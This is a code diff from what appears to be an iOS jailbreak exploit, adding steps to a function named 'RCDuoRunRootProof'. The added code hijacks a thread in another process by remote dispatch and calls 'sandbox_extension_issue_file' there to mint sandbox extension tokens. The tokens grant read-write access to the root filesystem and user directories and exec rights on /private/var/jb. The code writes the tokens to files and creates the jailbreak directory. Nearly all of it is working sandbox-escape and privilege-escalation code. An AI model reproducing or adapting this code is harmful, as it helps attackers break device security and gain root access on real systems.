@@ -848,20 +848,49 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     const char* sbProfile = "quicklookd";
     const char* sbContainer = "/";
     const char* sbPolicy = "Sandbox";
+    uint64_t issueFileFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+    uint64_t strlenFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "strlen");
+    uint64_t mkdirFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "mkdir");
+    if (!issueFileFn || !strlenFn || !mkdirFn)
+        return RCFail(error, 164, @"sandbox extension issue symbols were unavailable");
 
-    char spawnTable[0x800] = {0};
+    enum { RCTokenCount = 6 };
+    const char* tokenNames[RCTokenCount] = {
+        "tok_root_all_rw", "tok_jb_rw", "tok_root_rw", "tok_tmp_rw", "tok_mobile_rw", "tok_jb_exec"
+    };
+    const char* tokenClasses[RCTokenCount] = {
+        "com.apple.app-sandbox.read-write", "com.apple.app-sandbox.read-write", "com.apple.app-sandbox.read-write",
+        "com.apple.app-sandbox.read-write", "com.apple.app-sandbox.read-write", "com.apple.sandbox.executable"
+    };
+    const char* tokenPaths[RCTokenCount] = {
+        "/", "/private/var/jb", "/private/var/root", "/tmp", "/private/var/mobile", "/private/var/jb"
+    };
+    NSString* helperDir = [helperOutput stringByDeletingLastPathComponent];
+
+    char spawnTable[0x1000] = {0};
     size_t spawnLength = 0;
     size_t exeOff = 0, arg0Off = 0, arg1Off = 0, arg2Off = 0, env0Off = 0, env1Off = 0;
     size_t sbProfileOff = 0, sbContainerOff = 0, sbPolicyOff = 0;
-    if (!RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, executable.fileSystemRepresentation, &exeOff) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg0, &arg0Off) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg1, &arg1Off) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg2, &arg2Off) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env0, &env0Off) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env1, &env1Off) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbProfile, &sbProfileOff) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbContainer, &sbContainerOff) ||
-        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbPolicy, &sbPolicyOff))
+    size_t tokenClassOff[RCTokenCount] = {0}, tokenPathOff[RCTokenCount] = {0}, tokenFileOff[RCTokenCount] = {0};
+    BOOL spawnStringsOK =
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, executable.fileSystemRepresentation, &exeOff) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg0, &arg0Off) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg1, &arg1Off) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg2, &arg2Off) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env0, &env0Off) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env1, &env1Off) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbProfile, &sbProfileOff) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbContainer, &sbContainerOff) &&
+        RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, sbPolicy, &sbPolicyOff);
+    for (int i = 0; spawnStringsOK && i < RCTokenCount; ++i) {
+        NSString* tokenFile = [helperDir stringByAppendingPathComponent:[NSString stringWithUTF8String:tokenNames[i]]];
+        const char* tokenFilePath = tokenFile.fileSystemRepresentation;
+        spawnStringsOK =
+            RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, tokenClasses[i], &tokenClassOff[i]) &&
+            RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, tokenPaths[i], &tokenPathOff[i]) &&
+            RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, tokenFilePath, &tokenFileOff[i]);
+    }
+    if (!spawnStringsOK)
         return RCFail(error, 183, @"root helper spawn table is too large");
     size_t alignedLength = (spawnLength + 7) & ~(size_t)7;
     size_t argvOff = alignedLength;
@@ -899,6 +928,45 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
         }
     }
     free(spawnImage);
+
+    uint64_t jbMkdirResult = UINT64_MAX;
+    arguments[0] = remoteBuffer + tokenPathOff[1];
+    arguments[1] = 0755;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mkdirFn, arguments, 2, NULL, 0, &jbMkdirResult, error, @"token-mkdir-jb"))
+        return NO;
+    RCLog(logger, @"RC ROOT MKDIR /private/var/jb ret=%lld", (long long)(int64_t)jbMkdirResult);
+    for (int i = 0; i < RCTokenCount; ++i) {
+        uint64_t tokenPtr = 0, tokenLen = 0, tokFd = UINT64_MAX, tokWritten = 0, tokClosed = UINT64_MAX;
+        arguments[0] = remoteBuffer + tokenClassOff[i];
+        arguments[1] = remoteBuffer + tokenPathOff[i];
+        arguments[2] = 0;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, issueFileFn, arguments, 3, NULL, 0, &tokenPtr, error, @"token-issue"))
+            return NO;
+        if (tokenPtr) {
+            arguments[0] = tokenPtr;
+            if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, strlenFn, arguments, 1, NULL, 0, &tokenLen, error, @"token-strlen"))
+                return NO;
+            if (tokenLen > 0 && tokenLen < 4096) {
+                arguments[0] = remoteBuffer + tokenFileOff[i];
+                arguments[1] = 0x601ULL; // O_WRONLY | O_CREAT | O_TRUNC
+                arguments[2] = 0644;
+                if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, openFn, arguments, 3, NULL, 0, &tokFd, error, @"token-open"))
+                    return NO;
+                if ((int64_t)tokFd >= 0) {
+                    arguments[0] = tokFd;
+                    arguments[1] = tokenPtr;
+                    arguments[2] = tokenLen;
+                    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, writeFn, arguments, 3, NULL, 0, &tokWritten, error, @"token-write"))
+                        return NO;
+                    arguments[0] = tokFd;
+                    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, closeFn, arguments, 1, NULL, 0, &tokClosed, error, @"token-close"))
+                        return NO;
+                }
+            }
+        }
+        RCLog(logger, @"RC ROOT TOKEN name=%s ptr=0x%llx len=%llu fd=%lld written=%llu/%llu close=%llu", tokenNames[i], (unsigned long long)tokenPtr, (unsigned long long)tokenLen, (long long)(int64_t)tokFd, (unsigned long long)tokWritten, (unsigned long long)tokenLen, (unsigned long long)tokClosed);
+    }
+
     uint64_t attrInitResult = UINT64_MAX, personaResult = UINT64_MAX, personaUidResult = UINT64_MAX, personaGidResult = UINT64_MAX;
     uint64_t sbProfileResult = UINT64_MAX, sbContainerResult = UINT64_MAX, sbMacResult = UINT64_MAX;
     arguments[0] = remoteBuffer + attrCellOff;
